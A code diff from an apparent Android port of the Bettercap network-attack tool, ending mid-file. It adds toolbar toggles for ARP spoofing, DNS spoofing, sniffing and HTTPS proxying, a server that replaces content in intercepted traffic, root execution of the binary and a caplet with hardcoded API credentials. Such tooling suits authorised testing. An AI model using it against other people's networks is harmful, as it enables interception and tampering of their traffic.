-                    var icons = clone.querySelectorAll('i');
-                    for (var j = 0; j < icons.length; j++) {
-                        if (icons[j].parentNode) icons[j].parentNode.removeChild(icons[j]);
-                    }
-                    return (clone.textContent || '').trim();
-                }
-
-                function findSampleLi(nav, advancedLi) {
-                    var preferred = ['Events', 'LAN', 'Caplets', 'GPS', 'CAN', 'WiFi'];
-                    var lis = nav.querySelectorAll('li');
-                    for (var p = 0; p < preferred.length; p++) {
-                        for (var i = 0; i < lis.length; i++) {
-                            if (lis[i] === advancedLi) continue;
-                            if (getLiLabel(lis[i]) === preferred[p] && lis[i].querySelector('a')) {
-                                return lis[i];
-                            }
-                        }
-                    }
-                    for (var j = 0; j < lis.length; j++) {
-                        if (lis[j] === advancedLi) continue;
-                        var txt = getLiLabel(lis[j]);
-                        var html = lis[j].innerHTML || '';
-                        if (lis[j].querySelector('a') && txt !== 'Advanced' && txt !== 'Logout') {
-                            return lis[j];
-                        }
-                        if (lis[j].querySelector('a') && html.indexOf('fa-') !== -1 && html.indexOf('fa-cog') === -1 && html.indexOf('fa-sign-out') === -1) {
-                            return lis[j];
-                        }
-                    }
-                    return null;
-                }
-
-                function iconPrefixFrom(iconEl) {
-                    var prefix = 'fa';
-                    if (!iconEl || !iconEl.className) return prefix;
-                    var cls = ' ' + iconEl.className + ' ';
-                    if (cls.indexOf(' fa-solid ') !== -1) return 'fa-solid';
-                    if (cls.indexOf(' fa-regular ') !== -1) return 'fa-regular';
-                    if (cls.indexOf(' fa-brands ') !== -1) return 'fa-brands';
-                    if (cls.indexOf(' fas ') !== -1) return 'fas';
-                    if (cls.indexOf(' far ') !== -1) return 'far';
-                    if (cls.indexOf(' fab ') !== -1) return 'fab';
-                    if (cls.indexOf(' fal ') !== -1) return 'fal';
-                    if (cls.indexOf(' fa ') !== -1) return 'fa';
-                    if (cls.indexOf('fas') !== -1) return 'fas';
-                    if (cls.indexOf('far') !== -1) return 'far';
-                    if (cls.indexOf('fa-') !== -1) return 'fa';
-                    return prefix;
-                }
-
-                function replaceIcon(a, prefix, iconClass) {
-                    var icon = a.querySelector('i');
-                    if (!icon) {
-                        icon = document.createElement('i');
-                        a.insertBefore(icon, a.firstChild);
-                    }
-                    var keep = [];
-                    var classes = (icon.className || '').split(/\s+/);
-                    for (var i = 0; i < classes.length; i++) {
-                        var c = classes[i];
-                        if (!c) continue;
-                        if (c === 'fa' || c === 'fas' || c === 'far' || c === 'fal' || c === 'fab' ||
-                            c === 'fa-solid' || c === 'fa-regular' || c === 'fa-brands' ||
-                            c === 'fa-light' || c === 'fa-thin' || c === 'fa-duotone') continue;
-                        if (c === 'fa-fw' || c === 'fa-2x' || c === 'fa-3x' || c === 'fa-4x' || c === 'fa-5x' ||
-                            c === 'fa-spin' || c === 'fa-pulse' || c === 'fa-border' || c === 'fa-inverse' ||
-                            c === 'fa-stack' || c === 'fa-li' || c === 'fa-ul' ||
-                            c.indexOf('fa-rotate-') === 0 || c.indexOf('fa-flip-') === 0 || c.indexOf('fa-pull-') === 0) {
-                            keep.push(c);
-                        } else if (c.indexOf('fa-') === 0) {
-                            // descarta o glifo antigo
-                        } else {
-                            keep.push(c);
-                        }
-                    }
-                    icon.className = [prefix, iconClass].concat(keep).join(' ');
-                }
-
-                function replaceLabel(a, text) {
-                    var labels = a.querySelectorAll('.nav-text');
-                    var label = labels.length > 0 ? labels[0] : null;
-                    if (!label) {
-                        var spans = a.querySelectorAll('span');
-                        for (var i = 0; i < spans.length; i++) {
-                            var sp = spans[i];
-                            if (sp.className && String(sp.className).indexOf('badge') !== -1) continue;
-                            if (sp.querySelector('i')) continue;
-                            if ((sp.textContent || '').trim().length > 0) {
-                                label = sp;
-                                break;
-                            }
-                        }
-                    }
-                    if (!label) {
-                        var divs = a.querySelectorAll('div');
-                        for (var d = 0; d < divs.length; d++) {
-                            if ((divs[d].textContent || '').trim().length > 0) {
-                                label = divs[d];
-                                break;
-                            }
-                        }
-                    }
-                    if (!label) {
-                        label = document.createElement('span');
-                        label.className = 'nav-text';
-                        a.appendChild(label);
-                        var childNodes = Array.prototype.slice.call(a.childNodes);
-                        for (var c = 0; c < childNodes.length; c++) {
-                            var node = childNodes[c];
-                            if (node.nodeType === 3 && node.nodeValue && node.nodeValue.trim().length > 0) {
-                                a.removeChild(node);
-                            }
-                        }
-                    }
-                    label.className = (label.className ? label.className + ' ' : '') + 'nav-text';
-                    label.textContent = text;
-                    label.style.display = 'block';
-                }
-
-                function removeBadges(li) {
-                    var badges = li.querySelectorAll('.badge, .badge-pill, [class*="badge"]');
-                    for (var i = 0; i < badges.length; i++) {
-                        if (badges[i].parentNode) badges[i].parentNode.removeChild(badges[i]);
-                    }
-                }
-
-                var nativeLabelMap = {
-                    'fa-terminal': 'Events',
-                    'fa-sitemap': 'LAN',
-                    'fa-network-wired': 'LAN',
-                    'fa-wifi': 'WiFi',
-                    'fa-bluetooth': 'BLE',
-                    'fa-bluetooth-b': 'BLE',
-                    'fa-keyboard': 'HID',
-                    'fa-car': 'CAN',
-                    'fa-globe': 'GPS',
-                    'fa-satellite': 'GPS',
-                    'fa-scroll': 'Caplets',
-                    'fa-file': 'Caplets',
-                    'fa-file-alt': 'Caplets',
-                    'fa-cogs': 'Advanced',
-                    'fa-cog': 'Advanced',
-                    'fa-sign-out-alt': 'Logout',
-                    'fa-sign-out': 'Logout'
+                var nameMap = {
+                    'fa-terminal':'Events','fa-sitemap':'LAN','fa-network-wired':'LAN','fa-wifi':'WiFi',
+                    'fa-bluetooth':'BLE','fa-bluetooth-b':'BLE','fa-keyboard':'HID','fa-car':'CAN',
+                    'fa-globe':'GPS','fa-satellite':'GPS','fa-scroll':'Caplets','fa-file':'Caplets',
+                    'fa-file-alt':'Caplets','fa-cogs':'Advanced','fa-cog':'Advanced','fa-sign-out-alt':'Logout','fa-sign-out':'Logout'
                 };
-
-                function labelFromIcon(li) {
-                    var icon = li.querySelector('i');
-                    if (!icon) return '';
-                    var classes = (icon.className || '').split(/\s+/);
-                    for (var i = 0; i < classes.length; i++) {
-                        var c = classes[i];
-                        if (nativeLabelMap[c]) return nativeLabelMap[c];
-                        for (var key in nativeLabelMap) {
-                            if (c.indexOf(key) === 0) return nativeLabelMap[key];
-                        }
-                    }
-                    return '';
-                }
-
-                function ensureAllLabels() {
-                    var header = document.querySelector('ui-main-header');
-                    if (!header) return;
-                    var items = header.querySelectorAll('ul.navbar-nav li.nav-item');
-                    for (var i = 0; i < items.length; i++) {
+                function ensureLabels() {
+                    var h = document.querySelector('ui-main-header');
+                    if (!h) return;
+                    var items = h.querySelectorAll('ul.navbar-nav li.nav-item');
+                    for (var i=0; i<items.length; i++) {
                         var li = items[i];
                         var a = li.querySelector('a.nav-link') || li.querySelector('a');
                         if (!a) continue;
-                        var existing = a.querySelector('.nav-text');
-                        var text = '';
-                        if (li.id === 'bc-btn-http-li') text = 'HTTP';
-                        else if (li.id === 'bc-btn-sniff-li') text = 'Sniff';
-                        else if (li.id === 'bc-btn-arp-li') text = 'ARP';
-                        else if (li.id === 'bc-btn-dns-li') text = 'DNS';
-                        else if (li.id === 'bc-btn-https-li') text = 'HTTPS';
-                        else if (li.id === 'bc-btn-any-li') text = 'Any';
-                        else if (li.id === 'bc-btn-tcp-li') text = 'TCP';
-                        else if (li.id === 'bc-btn-replace-li') text = 'Replace';
-                        else if (li.getAttribute('data-bc-label')) text = li.getAttribute('data-bc-label');
-                        else if (existing && (existing.textContent || '').trim().length > 0) text = (existing.textContent || '').trim();
-                        else text = labelFromIcon(li);
-
-                        if (!text) {
-                            var clone = li.cloneNode(true);
-                            var badges = clone.querySelectorAll('.badge, .badge-pill, [class*="badge"]');
-                            for (var b = 0; b < badges.length; b++) {
-                                if (badges[b].parentNode) badges[b].parentNode.removeChild(badges[b]);
+                        var ex = a.querySelector('.nav-text');
+                        var t = '';
+                        if (li.id === 'bc-btn-http-li') t = 'HTTP';
+                        else if (li.id === 'bc-btn-sniff-li') t = 'Sniff';
+                        else if (li.id === 'bc-btn-arp-li') t = 'ARP';
+                        else if (li.id === 'bc-btn-dns-li') t = 'DNS';
+                        else if (li.id === 'bc-btn-https-li') t = 'HTTPS';
+                        else if (li.id === 'bc-btn-any-li') t = 'Any';
+                        else if (li.id === 'bc-btn-tcp-li') t = 'TCP';
+                        else if (li.id === 'bc-btn-replace-li') t = 'Replace';
+                        else if (li.getAttribute('data-bc-label')) t = li.getAttribute('data-bc-label');
+                        else if (ex && (ex.textContent || '').trim().length > 0) t = (ex.textContent || '').trim();
+                        else t = txt(li);
+                        if (!t) {
+                            var ic = li.querySelector('i');
+                            if (ic && ic.className) {
+                                var cs = ic.className.split(/\s+/);
+                                for (var k=0; k<cs.length; k++) {
+                                    if (nameMap[cs[k]]) { t = nameMap[cs[k]]; break; }
+                                    for (var key in nameMap) if (cs[k].indexOf(key) === 0) { t = nameMap[key]; break; }
+                                }
                             }
-                            var icons = clone.querySelectorAll('i');
-                            for (var j = 0; j < icons.length; j++) {
-                                if (icons[j].parentNode) icons[j].parentNode.removeChild(icons[j]);
-                            }
-                            text = (clone.textContent || '').trim();
                         }
-
-                        if (text) {
-                            replaceLabel(a, text);
+                        if (t) {
+                            var lbl = a.querySelector('.nav-text');
+                            if (!lbl) {
+                                var spans = a.querySelectorAll('span');
+                                for (var s=0; s<spans.length; s++) {
+                                    if ((spans[s].className || '').indexOf('badge') !== -1) continue;
+                                    if (spans[s].querySelector('i')) continue;
+                                    if ((spans[s].textContent || '').trim().length > 0) { lbl = spans[s]; break; }
+                                }
+                            }
+                            if (!lbl) { lbl = document.createElement('span'); lbl.className = 'nav-text'; a.appendChild(lbl); }
+                            lbl.textContent = t;
+                            lbl.style.display = 'block';
                         }
                     }
                 }
-
-                function addToolbarButtons() {
-                    var header = document.querySelector('ui-main-header');
-                    if (!header) return false;
-
-                    var targetNav = findTargetNav(header);
-                    if (!targetNav) return false;
-
-                    var advancedLi = findAdvancedLi(targetNav);
-                    if (!advancedLi) return false;
-
-                    var existing = [
-                        'bc-btn-http-li',
-                        'bc-btn-sniff-li',
-                        'bc-btn-arp-li',
-                        'bc-btn-dns-li',
-                        'bc-btn-https-li',
-                        'bc-btn-any-li',
-                        'bc-btn-tcp-li',
-                        'bc-btn-replace-li'
+                function addBtns() {
+                    var h = document.querySelector('ui-main-header');
+                    if (!h) return false;
+                    var navs = h.querySelectorAll('ul.navbar-nav');
+                    var nav = null;
+                    for (var i=0; i<navs.length; i++) {
+                        if ((navs[i].textContent || '').indexOf('Advanced') !== -1 || (navs[i].innerHTML || '').indexOf('fa-cog') !== -1) { nav = navs[i]; break; }
+                    }
+                    if (!nav) return false;
+                    var lis = nav.querySelectorAll('li');
+                    var adv = null;
+                    for (var j=0; j<lis.length; j++) {
+                        if ((lis[j].textContent || '').indexOf('Advanced') !== -1 || (lis[j].innerHTML || '').indexOf('fa-cog') !== -1) { adv = lis[j]; break; }
+                    }
+                    if (!adv) return false;
+                    if (document.getElementById('bc-btn-replace-li')) { ensureLabels(); return true; }
+                    var sample = null;
+                    for (var s=0; s<lis.length; s++) {
+                        if (lis[s] === adv) continue;
+                        var t = txt(lis[s]);
+                        if (lis[s].querySelector('a') && t && t !== 'Logout' && t !== 'Advanced') { sample = lis[s]; break; }
+                    }
+                    if (!sample) return false;
+                    var sIcon = sample.querySelector('i');
+                    var pfx = 'fa';
+                    if (sIcon && sIcon.className) {
+                        var cls = ' ' + sIcon.className + ' ';
+                        if (cls.indexOf(' fas ') !== -1) pfx = 'fas';
+                        else if (cls.indexOf(' far ') !== -1) pfx = 'far';
+                        else if (cls.indexOf(' fa-solid ') !== -1) pfx = 'fa-solid';
+                    }
+                    var defs = [
+                        { id:'bc-btn-http-li', icon:'fa-exchange-alt', text:'HTTP', cmd:'http.proxy' },
+                        { id:'bc-btn-sniff-li', icon:'fa-eye', text:'Sniff', cmd:'net.sniff' },
+                        { id:'bc-btn-arp-li', icon:'fa-crosshairs', text:'ARP', cmd:'arp.spoof' },
+                        { id:'bc-btn-dns-li', icon:'fa-server', text:'DNS', cmd:'dns.spoof' },
+                        { id:'bc-btn-https-li', icon:'fa-lock', text:'HTTPS', cmd:'https.proxy' },
+                        { id:'bc-btn-any-li', icon:'fa-random', text:'Any', cmd:'any.proxy' },
+                        { id:'bc-btn-tcp-li', icon:'fa-plug', text:'TCP', cmd:'tcp.proxy' },
+                        { id:'bc-btn-replace-li', icon:'fa-magic', text:'Replace', cmd:'' }
                     ];
-                    var allPresent = true;
-                    for (var e = 0; e < existing.length; e++) {
-                        var el = document.getElementById(existing[e]);
-                        if (!el || el.getAttribute('data-bc-extra') !== 'v5' || el.parentNode !== targetNav) {
-                            allPresent = false;
-                            break;
-                        }
-                    }
-                    if (allPresent) {
-                        ensureAllLabels();
-                        return true;
-                    }
-
-                    removeOldExtras();
-                    for (var e2 = 0; e2 < existing.length; e2++) {
-                        var oldEl = document.getElementById(existing[e2]);
-                        if (oldEl && oldEl.parentNode) oldEl.parentNode.removeChild(oldEl);
-                    }
-
-                    var sampleLi = findSampleLi(targetNav, advancedLi);
-                    if (!sampleLi) return false;
-                    var sampleIcon = sampleLi.querySelector('i');
-                    var prefix = iconPrefixFrom(sampleIcon);
-
-                    var btns = [
-                        { id: 'bc-btn-http-li',  icon: 'fa-exchange-alt', text: 'HTTP',  cmd: 'http.proxy',  title: 'http.proxy on/off' },
-                        { id: 'bc-btn-sniff-li', icon: 'fa-eye',          text: 'Sniff', cmd: 'net.sniff',   title: 'net.sniff on/off' },
-                        { id: 'bc-btn-arp-li',   icon: 'fa-crosshairs',   text: 'ARP',   cmd: 'arp.spoof',   title: 'arp.spoof on/off' },
-                        { id: 'bc-btn-dns-li',   icon: 'fa-server',       text: 'DNS',   cmd: 'dns.spoof',   title: 'dns.spoof on/off' },
-                        { id: 'bc-btn-https-li', icon: 'fa-lock',         text: 'HTTPS', cmd: 'https.proxy', title: 'https.proxy on/off' },
-                        { id: 'bc-btn-any-li',   icon: 'fa-random',       text: 'Any',   cmd: 'any.proxy',   title: 'any.proxy on/off' },
-                        { id: 'bc-btn-tcp-li',   icon: 'fa-plug',         text: 'TCP',   cmd: 'tcp.proxy',   title: 'tcp.proxy on/off' },
-                        { id: 'bc-btn-replace-li', icon: 'fa-magic',      text: 'Replace', cmd: '',          title: 'Substituir conteudo (cSploit style)' }
-                    ];
-
-                    for (var b = 0; b < btns.length; b++) {
-                        var def = btns[b];
-                        var li = sampleLi.cloneNode(true);
-                        li.id = def.id;
-                        li.setAttribute('data-bc-extra', 'v5');
-                        li.setAttribute('data-bc-label', def.text);
+                    for (var b=0; b<defs.length; b++) {
+                        var d = defs[b];
+                        var li = sample.cloneNode(true);
+                        li.id = d.id;
+                        li.setAttribute('data-bc-label', d.text);
                         li.style.cursor = 'pointer';
-                        removeBadges(li);
-
-                        var a = li.querySelector('a');
-                        if (!a) {
-                            a = document.createElement('a');
-                            a.className = 'nav-link';
-                            li.appendChild(a);
-                        }
+                        var bs = li.querySelectorAll('.badge, .badge-pill, [class*="badge"]');
+                        for (var q=0; q<bs.length; q++) if (bs[q].parentNode) bs[q].parentNode.removeChild(bs[q]);
+                        var a = li.querySelector('a') || li.appendChild(document.createElement('a'));
+                        a.className = 'nav-link';
                         a.setAttribute('href', '#');
-                        a.title = def.title;
                         a.setAttribute('data-state', 'off');
-                        if (a.classList) a.classList.remove('active');
-
-                        replaceIcon(a, prefix, def.icon);
-                        replaceLabel(a, def.text);
-
-                        a.onclick = null;
-                        (function(anchor, d){
-                            anchor.addEventListener('click', function(e) {
+                        var ic = a.querySelector('i') || a.insertBefore(document.createElement('i'), a.firstChild);
+                        ic.className = pfx + ' ' + d.icon;
+                        var lbl = a.querySelector('.nav-text');
+                        if (!lbl) { lbl = document.createElement('span'); lbl.className = 'nav-text'; a.appendChild(lbl); }
+                        lbl.textContent = d.text;
+                        (function(anchor, def){
+                            anchor.onclick = null;
+                            anchor.addEventListener('click', function(e){
                                 e.preventDefault();
                                 e.stopPropagation();
-                                if (d.id === 'bc-btn-replace-li') {
-                                    if (window.Android && Android.openReplaceMenu) {
-                                        Android.openReplaceMenu();
-                                    }
+                                if (def.id === 'bc-btn-replace-li') {
+                                    if (window.Android && Android.openReplaceMenu) Android.openReplaceMenu();
                                     return;
                                 }
-                                var state = anchor.getAttribute('data-state') || 'off';
-                                var next = (state === 'off') ? 'on' : 'off';
-                                anchor.setAttribute('data-state', next);
-                                if (next === 'on') {
-                                    if (anchor.classList) anchor.classList.add('bc-extra-on');
-                                } else {
-                                    if (anchor.classList) anchor.classList.remove('bc-extra-on');
-                                }
-                                sendCommand(d.cmd + ' ' + next);
+                                var st = anchor.getAttribute('data-state') || 'off';
+                                var nx = (st === 'off') ? 'on' : 'off';
+                                anchor.setAttribute('data-state', nx);
+                                if (nx === 'on') { if (anchor.classList) anchor.classList.add('bc-extra-on'); }
+                                else { if (anchor.classList) anchor.classList.remove('bc-extra-on'); }
+                                sendCmd(def.cmd + ' ' + nx);
                             });
-                        })(a, def);
-
-                        targetNav.insertBefore(li, advancedLi);
+                        })(a, d);
+                        nav.insertBefore(li, adv);
                     }
+                    ensureLabels();
+                    if (window.setReplaceButtonActive) window.setReplaceButtonActive($initialActive);
+                    return true;
+                }
+                var tries = 0;
+                var tm = setInterval(function(){ if (addBtns()) clearInterval(tm); else if (++tries > 120) clearInterval(tm); ensureLabels(); }, 500);
+            })();
+        """.trimIndent()
+        webView.evaluateJavascript(js, null)
+    }
 
-                    ensureAllLabels();
-                    if (window.setReplaceButtonActive) {
-                        window.set
+    private fun showLogDialog() {
+        Thread {
+            val res = trySuCommand("tail -100 /data/local/tmp/bettercap.log 2>/dev/null || echo '(log vazio)'")
+            runOnUiThread {
+                AlertDialog.Builder(this)
+                    .setTitle("bettercap.log")
+                    .setMessage(res.output)
+                    .setPositiveButton("OK", null)
+                    .show()
+            }
+        }.start()
+    }
+
+    private inner class ReplacementServer(port: Int, private val rootDir: File) : NanoHTTPD(port) {
+        private fun mimeFromName(name: String): String {
+            val n = name.lowercase(Locale.US)
+            return when {
+                n.endsWith(".jpg") || n.endsWith(".jpeg") -> "image/jpeg"
+                n.endsWith(".png") -> "image/png"
+                n.endsWith(".gif") -> "image/gif"
+                n.endsWith(".webp") -> "image/webp"
+                n.endsWith(".bmp") -> "image/bmp"
+                n.endsWith(".svg") -> "image/svg+xml"
+                n.endsWith(".mp4") || n.endsWith(".m4v") -> "video/mp4"
+                n.endsWith(".webm") -> "video/webm"
+                n.endsWith(".ogv") -> "video/ogg"
+                n.endsWith(".mov") -> "video/quicktime"
+                n.endsWith(".mkv") -> "video/x-matroska"
+                n.endsWith(".3gp") -> "video/3gpp"
+                n.endsWith(".js") -> "application/javascript"
+                n.endsWith(".css") -> "text/css"
+                n.endsWith(".html") -> "text/html"
+                else -> "application/octet-stream"
+            }
+        }
+
+        private fun findHeader(session: IHTTPSession, name: String): String? {
+            for ((k, v) in session.headers) if (k.equals(name, ignoreCase = true)) return v
+            return null
+        }
+
+        override fun serve(session: IHTTPSession): Response {
+            var clean = session.uri.trimStart('/')
+            if (clean.isEmpty()) clean = "index.html"
+            if (clean.contains("..")) return newFixedLengthResponse(Response.Status.NOT_FOUND, "text/plain", "Not found")
+            val file = File(rootDir, clean)
+            if (!file.exists() || !file.isFile) return newFixedLengthResponse(Response.Status.NOT_FOUND, "text/plain", "Not found")
+            val mime = mimeFromName(file.name)
+            val total = file.length()
+            if (total <= 0) {
+                val empty = newFixedLengthResponse(Response.Status.OK, mime, ByteArrayInputStream(ByteArray(0)), 0L)
+                empty.addHeader("Access-Control-Allow-Origin", "*")
+                empty.addHeader("Accept-Ranges", "bytes")
+                return empty
+            }
+            val rangeHeader = findHeader(session, "range")
+            if (rangeHeader != null && rangeHeader.startsWith("bytes=")) {
+                try {
+                    val spec = rangeHeader.substringAfter("bytes=").substringBefore(",")
+                    val parts = spec.split("-")
+                    var start = parts.getOrNull(0)?.toLongOrNull() ?: -1L
+                    var end = parts.getOrNull(1)?.toLongOrNull() ?: -1L
+                    if (start < 0 && end > 0) { start = (total - end).coerceAtLeast(0); end = total - 1 }
+                    else { if (start < 0) start = 0; if (end < 0 || end >= total) end = total - 1 }
+                    if (start in 0 until total && end >= start && end < total) {
+                        val len = end - start + 1
+                        val fis = FileInputStream(file)
+                        fis.channel.position(start)
+                        val resp = newFixedLengthResponse(Response.Status.PARTIAL_CONTENT, mime, fis, len)
+                        resp.addHeader("Content-Range", "bytes $start-$end/$total")
+                        resp.addHeader("Accept-Ranges", "bytes")
+                        resp.addHeader("Access-Control-Allow-Origin", "*")
+                        return resp
+                    }
+                } catch (_: Throwable) {}
+            }
+            val fis = FileInputStream(file)
+            val resp = newFixedLengthResponse(Response.Status.OK, mime, fis, total)
+            resp.addHeader("Accept-Ranges", "bytes")
+            resp.addHeader("Access-Control-Allow-Origin", "*")
+            return resp
+        }
+    }
+
+    private inner class AssetServer(port: Int) : NanoHTTPD(port) {
+        override fun serve(session: IHTTPSession): Response {
+            var path = session.uri
+            if (path == "/" || path.isEmpty()) path = "/index.html"
+            val clean = path.removePrefix("/")
+            val mime = when {
+                clean.endsWith(".html") -> "text/html"
+                clean.endsWith(".js") -> "application/javascript"
+                clean.endsWith(".css") -> "text/css"
+                clean.endsWith(".png") -> "image/png"
+                clean.endsWith(".jpg") || clean.endsWith(".jpeg") -> "image/jpeg"
+                clean.endsWith(".svg") -> "image/svg+xml"
+                clean.endsWith(".json") -> "application/json"
+                clean.endsWith(".ico") -> "image/x-icon"
+                clean.endsWith(".woff") -> "font/woff"
+                clean.endsWith(".woff2") -> "font/woff2"
+                clean.endsWith(".ttf") -> "font/ttf"
+                clean.endsWith(".map") -> "application/json"
+                else -> "application/octet-stream"
+            }
+            return try {
+                val bytes = assets.open("ui/$clean").use { it.readBytes() }
+                newFixedLengthResponse(Response.Status.OK, mime, ByteArrayInputStream(bytes), bytes.size.toLong())
+            } catch (_: Throwable) {
+                try {
+                    val bytes = assets.open("ui/index.html").use { it.readBytes() }
+                    newFixedLengthResponse(Response.Status.OK, "text/html", ByteArrayInputStream(bytes), bytes.size.toLong())
+                } catch (e: Throwable) {
+                    newFixedLengthResponse(Response.Status.NOT_FOUND, "text/plain", "Not found")
+                }
+            }
+        }
+    }
+
+    private inner class MockApiServer(port: Int) : NanoHTTPD(port) {
+        private fun withCors(resp: Response): Response {
+            resp.addHeader("Access-Control-Allow-Origin", "*")
+            resp.addHeader("Access-Control-Allow-Methods", "GET, POST, OPTIONS")
+            resp.addHeader("Access-Control-Allow-Headers", "Content-Type, Authorization")
+            return resp
+        }
+
+        override fun serve(session: IHTTPSession): Response {
+            if (session.method == Method.OPTIONS) return withCors(newFixedLengthResponse(Response.Status.OK, "text/plain", ""))
+            val uri = session.uri
+            return when {
+                uri == "/api/session" && session.method == Method.GET -> withCors(newFixedLengthResponse(Response.Status.OK, "application/json", loadMockSession()))
+                uri == "/api/session" && session.method == Method.POST -> {
+                    val body = HashMap<String, String>()
+                    try { session.parseBody(body) } catch (_: Throwable) {}
+                    withCors(newFixedLengthResponse(Response.Status.OK, "application/json", "{\"success\":true}"))
+                }
+                uri.startsWith("/api/events") -> withCors(newFixedLengthResponse(Response.Status.OK, "application/json", "[]"))
+                uri.startsWith("/api/") -> withCors(newFixedLengthResponse(Response.Status.OK, "application/json", "{}"))
+                else -> withCors(newFixedLengthResponse(Response.Status.NOT_FOUND, "text/plain", "Not found"))
+            }
+        }
+    }
+
+    private fun loadMockSession(): String {
+        return try {
+            assets.open("mock_session.json").use { it.readBytes().toString(Charsets.UTF_8) }
+        } catch (_: Throwable) {
+            "{\"version\":\"2.43.0\",\"os\":\"android\",\"arch\":\"amd64\",\"active\":true,\"modules\":[],\"lan\":{\"hosts\":[]}}"
+        }
+    }
+
+    private fun startMockApiServer() {
+        try {
+            mockApiServer?.stop()
+            mockApiServer = MockApiServer(API_PORT).also { it.start(NanoHTTPD.SOCKET_READ_TIMEOUT, false) }
+        } catch (t: Throwable) {
+            Log.e(TAG, "Erro ao iniciar servidor mock da API", t)
+            throw t
+        }
+    }
+
+    private fun startPreviewServer() {
+        try {
+            previewServer?.stop()
+            previewServer = AssetServer(UI_PORT).also { it.start(NanoHTTPD.SOCKET_READ_TIMEOUT, false) }
+        } catch (t: Throwable) {
+            Log.e(TAG, "Erro ao iniciar servidor de preview", t)
+            throw t
+        }
+    }
+
+    private fun updateSplashStatus(text: String) {
+        runOnUiThread {
+            val escaped = text.replace("'", "\\'")
+            webView.evaluateJavascript("var el=document.getElementById('status'); if(el) el.innerText='$escaped';", null)
+        }
+    }
+
+    private fun updateSplashError(text: String) {
+        runOnUiThread {
+            val escaped = text.replace("'", "\\'")
+            webView.evaluateJavascript(
+                "var sp=document.getElementById('spinner'); if(sp) sp.style.display='none';" +
+                "var el=document.getElementById('status'); if(el){ el.innerText='Erro: $escaped'; el.style.color='#ff6b6b'; }",
+                null
+            )
+        }
+    }
+
+    private fun buildSplashHtml(): String {
+        var logoDataUri = ""
+        try {
+            assets.open("ui/assets/images/logo.png").use { inp ->
+                val bytes = inp.readBytes()
+                logoDataUri = "data:image/png;base64," + Base64.encodeToString(bytes, Base64.NO_WRAP)
+            }
+        } catch (_: Throwable) {}
+        val imgTag = if (logoDataUri.isNotEmpty()) "<img class='logo' src='$logoDataUri' alt='Bettercap' />" else ""
+        return "<!DOCTYPE html><html><head><meta charset='utf-8'>" +
+                "<meta name='viewport' content='width=device-width, initial-scale=1'>" +
+                "<style>" +
+                "html,body{margin:0;padding:0;height:100%;background:#111315;color:#e8eaed;font-family:monospace,sans-serif;display:flex;align-items:center;justify-content:center;}" +
+                ".wrap{text-align:center;padding:24px;max-width:85%;}" +
+                ".logo{width:120px;height:120px;object-fit:contain;margin-bottom:16px;}" +
+                "h1{font-size:1.4rem;color:#00d492;margin:0 0 6px 0;letter-spacing:1px;}" +
+                ".credit{font-size:0.95rem;color:#9aa0a6;margin-bottom:22px;}" +
+                ".spinner{width:32px;height:32px;border:3px solid #2a2e33;border-top-color:#00d492;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 14px auto;}" +
+                "@keyframes spin{to{transform:rotate(360deg);}}" +
+                "#status{font-size:0.9rem;color:#bdc1c6;margin-bottom:16px;}" +
+                ".btn{background:#1e2127;color:#00d492;border:1px solid #00d492;padding:8px 18px;border-radius:6px;font-family:inherit;font-size:0.85rem;cursor:pointer;margin:4px;}" +
+                ".btn:active{background:#00d492;color:#111315;}" +
+                ".btn-danger{background:#3a1e1e;color:#ff6b6b;border-color:#ff6b6b;}" +
+                ".btn-danger:active{background:#ff6b6b;color:#111315;}" +
+                "#diagOverlay{display:none;position:fixed;inset:0;background:#0d0f12;color:#e8eaed;z-index:99999;padding:16px;overflow:auto;text-align:left;}" +
+                "#diagOverlay pre{white-space:pre-wrap;word-break:break-word;font-size:0.8rem;margin:8px 0;}" +
+                "</style>" +
+                "<script>" +
+                "function showDiag(txt){ var o=document.getElementById('diagOverlay'); document.getElementById('diagText').innerText=txt; o.style.display='block'; }" +
+                "function hideDiag(){ document.getElementById('diagOverlay').style.display='none'; }" +
+                "</script>" +
+                "</head><body><div class='wrap'>" + imgTag +
+                "<h1>Bettercap</h1><div class='credit'>Port Android por Fabinhojcr</div>" +
+                "<div id='spinner' class='spinner'></div><div id='status'>Preparando ambiente...</div>" +
+                "<div><button class='btn' onclick='Android.openLog()'>Ver log</button>" +
+                "<button class='btn' onclick='Android.runDiag()'>Diagnostico root</button>" +
+                "<button class='btn btn-danger' onclick='Android.closeApp()'>Fechar app</button></div></div>" +
+                "<div id='diagOverlay'><button class='btn' onclick='hideDiag()'>Voltar</button><pre id='diagText'></pre></div>" +
+                "</body></html>"
+    }
+
+    private fun copyAssetDir(assetPath: String, destDir: File) {
+        val children = assets.list(assetPath) ?: return
+        if (children.isEmpty()) {
+            destDir.parentFile?.mkdirs()
+            assets.open(assetPath).use { inp -> destDir.outputStream().use { out -> inp.copyTo(out) } }
+        } else {
+            destDir.mkdirs()
+            for (child in children) copyAssetDir("$assetPath/$child", File(destDir, child))
+        }
+    }
+
+    private fun pickBinaryAsset(): String {
+        for (abi in Build.SUPPORTED_ABIS) {
+            when {
+                abi.startsWith("arm64") -> return "bettercap_android_arm64"
+                abi.startsWith("x86_64") -> return "bettercap_android_x86_64"
+            }
+        }
+        throw RuntimeException("ABI nao suportada: " + Build.SUPPORTED_ABIS.joinToString())
+    }
+
+    private fun startBettercap(): Boolean {
+        val assetName = pickBinaryAsset()
+        val cacheBin = File(cacheDir, assetName)
+        assets.open(assetName).use { inp -> cacheBin.outputStream().use { out -> inp.copyTo(out) } }
+        cacheBin.setExecutable(true, false)
+
+        val cacheUi = File(cacheDir, "ui")
+        cacheUi.deleteRecursively()
+        copyAssetDir("ui", cacheUi)
+
+        val caplet = File(cacheDir, "bettercap-ui.cap")
+        caplet.writeText(
+            "set api.rest.address 127.0.0.1\n" +
+            "set api.rest.port $API_PORT\n" +
+            "set api.rest.username user\n" +
+            "set api.rest.password pass\n" +
+            "set http.server.address 127.0.0.1\n" +
+            "set http.server.port $UI_PORT\n" +
+            "set http.server.path /data/local/tmp/ui\n" +
+            "set net.show.sort ip asc\n" +
+            "set https.server.certificate /data/local/tmp/bettercap-httpd.cert.pem\n" +
+            "set https.server.key /data/local/tmp/bettercap-httpd.key.pem\n" +
+            "set https.proxy.certificate /data/local/tmp/bettercap-ca.cert.pem\n" +
+            "set https.proxy.key /data/local/tmp/bettercap-ca.key.pem\n" +
+            "set dns.proxy.certificate /data/local/tmp/bettercap-ca.cert.pem\n" +
+            "set dns.proxy.key /data/local/tmp/bettercap-ca.key.pem\n" +
